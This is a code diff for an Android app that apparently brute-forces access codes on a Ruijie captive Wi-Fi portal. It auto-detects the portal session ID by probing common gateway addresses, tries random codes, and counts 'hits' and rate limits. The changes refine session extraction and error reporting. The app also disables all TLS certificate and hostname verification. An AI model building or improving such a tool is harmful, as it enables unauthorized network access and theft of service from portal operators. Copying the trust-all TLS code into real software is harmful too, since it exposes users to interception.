@@ -4,7 +4,6 @@ import android.app.Activity;
 import android.content.ClipData;
 import android.content.ClipboardManager;
 import android.content.Context;
-import android.content.SharedPreferences;
 import android.graphics.Color;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
@@ -53,6 +52,8 @@ import javax.net.ssl.X509TrustManager;
 
 public class MainActivity extends Activity {
 
+    private static final String DEFAULT_PORTAL_BASE = "https://portal-mm-as.ruijienetworks.com";
+
     private final Handler ui = new Handler(Looper.getMainLooper());
     private final SecureRandom rng = new SecureRandom();
     private final Set<String> triedCodes = new HashSet<>();
@@ -62,6 +63,7 @@ public class MainActivity extends Activity {
     private volatile boolean running = false;
     private volatile String portalBase = null;
     private volatile String sessionId = null;
+    private volatile String lastErrorReason = null;
     private int testedCount = 0;
     private int hitsCount = 0;
     private int limitsCount = 0;
@@ -119,7 +121,7 @@ public class MainActivity extends Activity {
             SSLContext ctx = SSLContext.getInstance("TLS");
             ctx.init(null, tm, new SecureRandom());
             HttpsURLConnection.setDefaultSSLSocketFactory(ctx.getSocketFactory());
-            HttpsURLConnection.setDefaultHostnameVerifier(new javax.net.ssl.HostnameVerifier() { public boolean verify(String h, javax.net.ssl.SSLSession sess) { return true; } });
+            HttpsURLConnection.setDefaultHostnameVerifier((h, sess) -> true);
         } catch (Exception ignored) {}
     }
 
@@ -142,14 +144,27 @@ public class MainActivity extends Activity {
             }
             int code = conn.getResponseCode();
             InputStream is = code >= 400 ? conn.getErrorStream() : conn.getInputStream();
-            if (is == null) return "";
-            BufferedReader br = new BufferedReader(new InputStreamReader(is, StandardCharsets.UTF_8));
+            String headerUrl = conn.getURL() != null ? conn.getURL().toString() : "";
             StringBuilder sb = new StringBuilder();
-            String line;
-            while ((line = br.readLine()) != null) sb.append(line);
-            br.close();
+            if (!headerUrl.isEmpty()) sb.append("URL=").append(headerUrl).append("\n");
+            if (is != null) {
+                try (BufferedReader br = new BufferedReader(new InputStreamReader(is, StandardCharsets.UTF_8))) {
+                    String line;
+                    while ((line = br.readLine()) != null) sb.append(line);
+                }
+            }
+            if (code >= 400 && sb.length() == 0) {
+                lastErrorReason = "HTTP " + code;
+                return null;
+            }
+            lastErrorReason = null;
             return sb.toString();
         } catch (Exception e) {
+            String msg = e.getClass().getSimpleName();
+            if (e.getMessage() != null && !e.getMessage().isEmpty()) {
+                msg += ": " + e.getMessage();
+            }
+            lastErrorReason = msg;
             return null;
         } finally {
             if (conn != null) conn.disconnect();
@@ -157,38 +172,64 @@ public class MainActivity extends Activity {
     }
 
     private String extractSid(String text) {
-        if (text == null) return null;
-        Matcher m = Pattern.compile("sessionId[=:\"'\\s]+([a-zA-Z0-9_-]{6,})", Pattern.CASE_INSENSITIVE).matcher(text);
-        return m.find() ? m.group(1) : null;
+        if (text == null || text.isEmpty()) return null;
+        String[] patterns = new String[]{
+                "(?:sessionId|session_id|sid|session|token|ticket|uuid)[=:\"']+([a-zA-Z0-9_-]{6,})",
+                "[?&]([a-fA-F0-9]{16,64})(?:&|$|#)",
+                "^\\??([a-fA-F0-9]{16,64})$"
+        };
+        for (String p : patterns) {
+            Matcher m = Pattern.compile(p, Pattern.CASE_INSENSITIVE).matcher(text.trim());
+            if (m.find()) return m.group(1);
+        }
+        return null;
+    }
+
+    private String extractBase(String urlOrText) {
+        if (urlOrText == null) return DEFAULT_PORTAL_BASE;
+        Matcher m = Pattern.compile("(https?://[^/\\s?#]+)").matcher(urlOrText);
+        return m.find() ? m.group(1) : DEFAULT_PORTAL_BASE;
     }
 
     private String[] detectSession(String input) {
         String trimmed = input == null ? "" : input.trim();
         List<String> urls = new ArrayList<>();
+
         if (!trimmed.isEmpty()) {
-            String full = trimmed.contains("://") ? trimmed : "http://" + trimmed;
-            String sid = extractSid(full);
-            int idx = full.indexOf("://");
-            if (idx > 0) {
-                int slash = full.indexOf('/', idx + 3);
-                String base = slash > 0 ? full.substring(0, slash) : full;
-                if (sid != null) return new String[]{base, sid};
+            String sidFromInput = extractSid(trimmed);
+            if (trimmed.startsWith("?")) {
+                String base = DEFAULT_PORTAL_BASE;
+                if (sidFromInput != null) return new String[]{base, sidFromInput};
+                urls.add(base + "/" + trimmed);
+            } else if (trimmed.contains("://")) {
+                String base = extractBase(trimmed);
+                if (sidFromInput != null) return new String[]{base, sidFromInput};
+                urls.add(trimmed);
+                urls.add(base);
+            } else if (trimmed.matches("[a-fA-F0-9]{16,64}")) {
+                return new String[]{DEFAULT_PORTAL_BASE, trimmed};
+            } else {
+                String full = "https://" + trimmed;
+                String base = extractBase(full);
+                if (sidFromInput != null) return new String[]{base, sidFromInput};
                 urls.add(full);
+                urls.add("http://" + trimmed);
                 urls.add(base);
             }
         }
+
+        urls.add(DEFAULT_PORTAL_BASE);
         urls.add("http://connectivitycheck.gstatic.com/generate_204");
         urls.add("http://192.168.1.1");
         urls.add("http://192.168.0.1");
         urls.add("http://192.168.110.1");
+
         for (String u : urls) {
             String body = httpRequest("GET", u, null, 3500);
+            if (body == null) continue;
             String sid = extractSid(body);
             if (sid != null) {
-                int idx = u.indexOf("://");
-                int slash = idx > 0 ? u.indexOf('/', idx + 3) : -1;
-                String base = slash > 0 ? u.substring(0, slash) : u;
-                return new String[]{base, sid};
+                return new String[]{extractBase(body.contains("URL=") ? body : u), sid};
             }
         }
         return null;
@@ -231,7 +272,8 @@ public class MainActivity extends Activity {
     private void updateUi() {
         ui.post(() -> {
             statusTarget.setText("TARGET: " + (portalBase != null ? portalBase : "--------"));
-            statusStats.setText("Tested: " + testedCount + " | Hits: " + hitsCount + " | Limits: " + limitsCount + " | Errors: " + errorsCount);
+            String errSuffix = (lastErrorReason != null && !lastErrorReason.isEmpty()) ? " (" + lastErrorReason + ")" : "";
+            statusStats.setText("Tested: " + testedCount + " | Hits: " + hitsCount + " | Limits: " + limitsCount + " | Errors: " + errorsCount + errSuffix);
             if (hitsList.isEmpty()) {
                 hitsTv.setText("No hits captured yet.");
                 dbTv.setText("No saved hits yet.");
@@ -262,11 +304,18 @@ public class MainActivity extends Activity {
 
         while (running) {
             if (portalBase == null || sessionId == null) {
-                ui.post(() -> sessionTv.setText("  Detecting..."));
+                ui.post(() -> {
+                    sessionTv.setText("  Detecting...");
+                    sessionTv.setTextColor(Color.parseColor("#FACC15"));
+                });
                 String[] found = detectSession(urlHint);
                 if (found == null) {
                     errorsCount++;
                     updateUi();
+                    ui.post(() -> {
+                        sessionTv.setText("  Not detected" + (lastErrorReason != null ? " (" + lastErrorReason + ")" : ""));
+                        sessionTv.setTextColor(Color.parseColor("#F87171"));
+                    });
                     sleepSafe(2500);
                     continue;
                 }
@@ -310,7 +359,7 @@ public class MainActivity extends Activity {
                                 limitsCount++;
                                 sessionId = null;
                                 sleepSafe(5000);
-                            } else if (low.contains("expired")) {
+                            } else if (low.contains("expired") || low.contains("invalid session")) {
                                 sessionId = null;
                             }
                         }
@@ -411,7 +460,6 @@ public class MainActivity extends Activity {
         dbView.setVisibility(LinearLayout.GONE);
         root.addView(dbView);
 
-        // URL / Detect Card
         LinearLayout urlCard = new LinearLayout(this);
         urlCard.setOrientation(LinearLayout.VERTICAL);
         urlCard.setPadding(20, 18, 20, 18);
@@ -439,7 +487,6 @@ public class MainActivity extends Activity {
         urlCard.addView(detRow);
         scannerView.addView(urlCard);
 
-        // Params Card
         LinearLayout paramCard = new LinearLayout(this);
         paramCard.setOrientation(LinearLayout.VERTICAL);
         paramCard.setPadding(20, 18, 20, 18);
@@ -521,7 +568,6 @@ public class MainActivity extends Activity {
         paramCard.addView(actRow);
         scannerView.addView(paramCard);
 
-        // Status Card
         LinearLayout stCard = new LinearLayout(this);
         stCard.setOrientation(LinearLayout.VERTICAL);
         stCard.setPadding(20, 18, 20, 18);
@@ -543,7 +589,6 @@ public class MainActivity extends Activity {
         stCard.addView(statusStats);
         scannerView.addView(stCard);
 
-        // Hits Card
         LinearLayout hitCard = new LinearLayout(this);
         hitCard.setOrientation(LinearLayout.VERTICAL);
         hitCard.setPadding(20, 18, 20, 18);
@@ -577,7 +622,6 @@ public class MainActivity extends Activity {
         hitCard.addView(hitsTv);
         scannerView.addView(hitCard);
 
-        // DB View
         LinearLayout dbCard = new LinearLayout(this);
         dbCard.setOrientation(LinearLayout.VERTICAL);
         dbCard.setPadding(20, 18, 20, 18);
@@ -588,49 +632,63 @@ public class MainActivity extends Activity {
         dbCard.addView(dbTv);
         dbView.addView(dbCard);
 
-        tabScanner.setOnClickListener(new android.view.View.OnClickListener() { public void onClick(android.view.View v) { scannerView.setVisibility(LinearLayout.VISIBLE);
+        tabScanner.setOnClickListener(v -> {
+            scannerView.setVisibility(LinearLayout.VISIBLE);
             dbView.setVisibility(LinearLayout.GONE);
             tabScanner.setBackground(btnBg(orange, 0, 999f));
             tabScanner.setTextColor(Color.WHITE);
             tabDb.setBackground(btnBg(Color.TRANSPARENT, 0, 999f));
-            tabDb.setTextColor(Color.parseColor("#334155")); } });
-        tabDb.setOnClickListener(new android.view.View.OnClickListener() { public void onClick(android.view.View v) { scannerView.setVisibility(LinearLayout.GONE);
+            tabDb.setTextColor(Color.parseColor("#334155"));
+        });
+        tabDb.setOnClickListener(v -> {
+            scannerView.setVisibility(LinearLayout.GONE);
             dbView.setVisibility(LinearLayout.VISIBLE);
             tabDb.setBackground(btnBg(orange, 0, 999f));
             tabDb.setTextColor(Color.WHITE);
             tabScanner.setBackground(btnBg(Color.TRANSPARENT, 0, 999f));
-            tabScanner.setTextColor(Color.parseColor("#334155")); } });
+            tabScanner.setTextColor(Color.parseColor("#334155"));
+        });
 
-        detectBtn.setOnClickListener(v -> new Thread(() -> {
-            String[] found = detectSession(urlInput.getText().toString());
-            ui.post(() -> {
-                if (found != null) {
-                    portalBase = found[0];
-                    sessionId = found[1];
-                    sessionTv.setText("  OK: " + sessionId);
-                    sessionTv.setTextColor(Color.parseColor("#34D399"));
-                    statusTarget.setText("TARGET: " + portalBase);
-                } else {
-                    sessionTv.setText("  Not detected");
-                    sessionTv.setTextColor(Color.parseColor("#F87171"));
-                }
-            });
-        }).start());
+        detectBtn.setOnClickListener(v -> {
+            sessionTv.setText("  Detecting...");
+            sessionTv.setTextColor(Color.parseColor("#FACC15"));
+            new Thread(() -> {
+                String[] found = detectSession(urlInput.getText().toString());
+                ui.post(() -> {
+                    if (found != null) {
+                        portalBase = found[0];
+                        sessionId = found[1];
+                        sessionTv.setText("  OK: " + sessionId);
+                        sessionTv.setTextColor(Color.parseColor("#34D399"));
+                        statusTarget.setText("TARGET: " + portalBase);
+                    } else {
+                        sessionTv.setText("  Not detected" + (lastErrorReason != null ? " (" + lastErrorReason + ")" : ""));
+                        sessionTv.setTextColor(Color.parseColor("#F87171"));
+                    }
+                });
+            }).start();
+        });
 
-        startBtn.setOnClickListener(new android.view.View.OnClickListener() { public void onClick(android.view.View v) { if (running) return;
+        startBtn.setOnClickListener(v -> {
+            if (running) return;
             running = true;
-            new Thread(new Runnable() { public void run() { runLoop(); } }).start(); } });
+            new Thread(this::runLoop).start();
+        });
 
         stopBtn.setOnClickListener(v -> running = false);
 
-        copyBtn.setOnClickListener(new android.view.View.OnClickListener() { public void onClick(android.view.View v) { ClipboardManager cm = (ClipboardManager) getSystemService(Context.CLIPBOARD_SERVICE);
+        copyBtn.setOnClickListener(v -> {
+            ClipboardManager cm = (ClipboardManager) getSystemService(Context.CLIPBOARD_SERVICE);
             if (cm != null) {
                 cm.setPrimaryClip(ClipData.newPlainText("hits", hitsTv.getText().toString()));
                 Toast.makeText(MainActivity.this, "Copied", Toast.LENGTH_SHORT).show();
-            } } });
+            }
+        });
 
-        clrBtn.setOnClickListener(new android.view.View.OnClickListener() { public void onClick(android.view.View v) { hitsList.clear();
-            updateUi(); } });
+        clrBtn.setOnClickListener(v -> {
+            hitsList.clear();
+            updateUi();
+        });
 
         setContentView(scroll);
     }
